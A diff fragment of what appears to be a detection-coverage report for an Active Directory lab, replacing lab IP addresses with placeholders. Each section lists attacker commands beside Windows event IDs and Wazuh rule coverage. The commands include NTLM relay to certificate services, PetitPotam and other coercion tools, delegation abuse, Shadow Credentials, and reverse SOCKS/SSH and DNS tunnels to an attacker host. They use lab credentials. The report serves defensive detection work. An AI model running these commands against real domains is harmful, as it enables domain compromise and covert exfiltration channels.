   -ca SEVENKINGDOMS-CA -template User -upn administrator@sevenkingdoms.local
 ```
 
@@ -1595,9 +1595,9 @@ estate without first changing CA config, which itself would need admin on the DC
 
 ```bash
 # attacker: coerce + relay
-sudo impacket-ntlmrelayx -t http://192.168.56.10/certsrv/certfnsh.asp \
+sudo impacket-ntlmrelayx -t http://<dc01-ip>/certsrv/certfnsh.asp \
   -smb2support --adcs --template DomainController
-python3 PetitPotam.py 192.168.56.3 192.168.56.10
+python3 PetitPotam.py <attacker-ip> <dc01-ip>
 ```
 
 **Windows side:** **4624** type 3 (NTLM network logon to the CA host); **4886/4887** on issue;
@@ -1717,14 +1717,14 @@ gated by frequency or a subject allowlist before it can be called a detection.
 
 ```bash
 # enumerate
-impacket-findDelegation sevenkingdoms.local/vagrant:vagrant -dc-ip 192.168.56.10
-certipy find -u vagrant@sevenkingdoms.local -p vagrant -dc-ip 192.168.56.10 -stdout
+impacket-findDelegation sevenkingdoms.local/vagrant:vagrant -dc-ip <dc01-ip>
+certipy find -u vagrant@sevenkingdoms.local -p vagrant -dc-ip <dc01-ip> -stdout
 
 # set unconstrained delegation on a controlled account (needs write on the object)
-impacket-addcomputer sevenkingdoms.local/vagrant:vagrant -dc-ip 192.168.56.10 \
+impacket-addcomputer sevenkingdoms.local/vagrant:vagrant -dc-ip <dc01-ip> \
   -computer-name 'UNCONST$' -computer-pass 'Passw0rd123!'
 python3 rbcd.py -delegate-from 'UNCONST$' -delegate-to 'DC01$' -action write \
-  -dc-ip 192.168.56.10 sevenkingdoms.local/vagrant:vagrant
+  -dc-ip <dc01-ip> sevenkingdoms.local/vagrant:vagrant
 ```
 
 **Windows side:** **5136** (directory object modified) on the target with
@@ -1757,11 +1757,11 @@ document.
 
 ```bash
 # Exchange / OWA enumeration
-python3 owa_enum.py --host 192.168.56.10 --user vagrant --password vagrant
+python3 owa_enum.py --host <dc01-ip> --user vagrant --password vagrant
 MailSniper.ps1 -ExchangeVersion Exchange2016 -GatherEmails
 
 # plain LDAP fallback — works on any DC, no Exchange required
-ldapsearch -x -H ldap://192.168.56.10 -D 'vagrant@sevenkingdoms.local' -w vagrant \
+ldapsearch -x -H ldap://<dc01-ip> -D 'vagrant@sevenkingdoms.local' -w vagrant \
   -b 'DC=sevenkingdoms,DC=local' '(objectClass=user)' mail proxyAddresses
 ```
 
@@ -1808,11 +1808,11 @@ almost no false positives — this is a cheap, high-value rule given only 3 even
 
 ```bash
 # unified
-Coercer coerce -u vagrant -p vagrant -d sevenkingdoms.local -l 192.168.56.3 --target 192.168.56.10
+Coercer coerce -u vagrant -p vagrant -d sevenkingdoms.local -l <attacker-ip> --target <dc01-ip>
 # individual
-python3 PetitPotam.py 192.168.56.3 192.168.56.10
-python3 printerbug.py sevenkingdoms.local/vagrant:vagrant@192.168.56.10 192.168.56.3
-python3 dfscoerce.py -u vagrant -p vagrant -d sevenkingdoms.local 192.168.56.3 192.168.56.10
+python3 PetitPotam.py <attacker-ip> <dc01-ip>
+python3 printerbug.py sevenkingdoms.local/vagrant:vagrant@<dc01-ip> <attacker-ip>
+python3 dfscoerce.py -u vagrant -p vagrant -d sevenkingdoms.local <attacker-ip> <dc01-ip>
 ```
 
 **Windows side:** **Sysmon EID 17/18** (named pipe created/connected) on `efsrpc`, `lsarpc`,
@@ -1873,7 +1873,7 @@ freeradius -X
 **Windows side:** none — no host telemetry exists for layer-2 attacks.
 **Wazuh:** **no rule.** `[NO-RULE]`
 **Measured verdict: `[N/A — no target]`.** Confirmed: the three targets are VMware VMs on
-`192.168.56.0/24` with no wireless adapter. There is no AP to spoof and no handshake to
+`<lab-subnet>` with no wireless adapter. There is no AP to spoof and no handshake to
 capture. Documented for completeness; it cannot be tested here.
 
 ---
@@ -1947,7 +1947,7 @@ therefore suspect and should be re-run across all 12 files.
 ### 26.2 Shadow Credentials (Whisker / pyWhisker / Certipy) — COVERED
 
 ```powershell
-.\Whisker.exe add /target:administrator /domain:north.sevenkingdoms.local /dc:192.168.56.11
+.\Whisker.exe add /target:administrator /domain:north.sevenkingdoms.local /dc:<dc02-ip>
 certipy shadow auto -u jon.snow@north.sevenkingdoms.local -p iknownothing -account administrator
 ```
 
@@ -1974,9 +1974,9 @@ specific rule shadows generic, no double-fire.
 
 ```bash
 ./chisel server -p 8888 --reverse          # Kali
-.\chisel.exe client 192.168.56.3:8888 R:1080:socks
+.\chisel.exe client <attacker-ip>:8888 R:1080:socks
 ./proxy -selfcert -laddr 0.0.0.0:11601     # ligolo-ng
-ssh -R 4444:127.0.0.1:22 root@192.168.56.3
+ssh -R 4444:127.0.0.1:22 root@<attacker-ip>
 ```
 
 **Windows side:** **Sysmon EID 1** (process + command line), **EID 3** (outbound connection).
@@ -2002,8 +2002,8 @@ SSH form. Covered; never exercised.
 ### 26.4 DNS tunnelling — dnscat2 — PARTIAL
 
 ```bash
-ruby dnscat2.rb --dns host=192.168.56.3,port=5353     # server
-.\dnscat2.exe --secret SECRET 192.168.56.3            # client
+ruby dnscat2.rb --dns host=<attacker-ip>,port=5353     # server
+.\dnscat2.exe --secret SECRET <attacker-ip>            # client
 ```
 
 **Windows side:** **Sysmon EID 22** (DNS query) — 974/day.
@@ -2050,7 +2050,7 @@ auditing is off**, so 4886/4887 never reach Wazuh even if the ACE is abused.
 
 ```bash
 addcomputer.py -computer-name 'EVIL$' -computer-pass 'P@ssword1!' \
-  north.sevenkingdoms.local/jon.snow:iknownothing -dc-ip 192.168.56.11
+  north.sevenkingdoms.local/jon.snow:iknownothing -dc-ip <dc02-ip>
 ```
 
 **Windows side:** **4741** (computer account created), **4720** (user created), **5136** on the container.
